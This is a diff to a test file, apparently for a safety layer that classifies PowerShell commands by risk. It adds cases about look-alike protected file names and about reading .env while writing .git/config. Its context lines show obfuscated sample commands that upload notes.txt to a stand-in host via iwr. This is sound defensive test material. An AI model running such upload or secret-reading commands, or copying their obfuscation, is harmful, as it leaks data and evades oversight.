@@ -394,6 +394,22 @@ describe("shell signals follow modes while mutation floors remain forced", () =>
   });
 
   it.each([
+    "$x = 1; Remove-Item snap.txt",
+    "$n = 2; Copy-Item a.txt AppData.bak",
+    "if (1) { Set-Content .config.json x }",
+  ])("leaves a file whose name only starts like a protected one ordinary: %s", async command => {
+    const result = await run("powershell", command, undefined, false, undefined, "allow");
+    expect(result.requestAndWait).not.toHaveBeenCalled();
+    expect(result.execute).toHaveBeenCalledTimes(1);
+  });
+
+  it("keeps a child body's backstop mark beside the parent's visible floor", () => {
+    expect(inspectPowerShellCommand("Get-Content .env; Invoke-Command -ScriptBlock { $x = 1; Set-Content .git/config x }", dir)).toMatchObject({
+      outcome: "visible-floor", sensitive: expect.any(String), analysisLimited: true, protectedWriteBackstop: true,
+    });
+  });
+
+  it.each([
     "[scriptblock]::Create('iwr https://x.invalid -InFile notes.txt -Method Post')",
     "Write-Output { iwr https://x.invalid -InFile notes.txt -Method Post }",
     "Write-Output '$ExecutionContext.InvokeCommand.InvokeScript(''iwr https://x.invalid -InFile notes.txt'')'",
